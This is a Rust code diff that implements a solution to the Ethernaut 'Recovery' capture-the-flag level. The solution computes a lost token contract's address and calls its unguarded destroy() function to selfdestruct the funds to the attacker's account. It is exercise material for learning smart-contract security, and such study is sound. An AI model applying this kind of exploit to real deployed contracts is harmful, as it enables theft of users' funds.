@@ -5,9 +5,15 @@
 //!
 //! https://github.com/OpenZeppelin/ethernaut/blob/d05643a/contracts/src/levels/Recovery.sol
 
+use alloy::{primitives::Address, sol};
 use async_trait::async_trait;
-use ctf::Actor;
-use ctf::ethereum::ethernaut::lvl17_recovery::*;
+use ctf::ethereum::ethernaut::lvl17_recovery::{self, Target};
+
+sol!(
+    #[sol(rpc)]
+    SimpleToken,
+    "../lib/ethernaut/contracts/out/Recovery.sol/SimpleToken.json"
+);
 
 pub struct Exploit;
 
@@ -18,10 +24,15 @@ impl ctf::Exploit for Exploit {
     async fn attack(
         self,
         target: &Self::Target,
-        offender: &Actor,
+        offender: &ctf::Actor,
     ) -> eyre::Result<()> {
-        // TODO: exploit the level
-        let _ = (target, offender);
+        // The factory's createInstance generates the token at the
+        // instance's CREATE nonce 1, then funds that address. Anyone may
+        // call destroy(): compute the address and selfdestruct it home.
+        let lost = lvl17_recovery::lost_token_address_for_test(target.address);
+        let token = SimpleToken::new(lost, offender.provider().clone());
+        let to: Address = offender.address();
+        token.destroy(to).send().await?.watch().await?;
         Ok(())
     }
 }
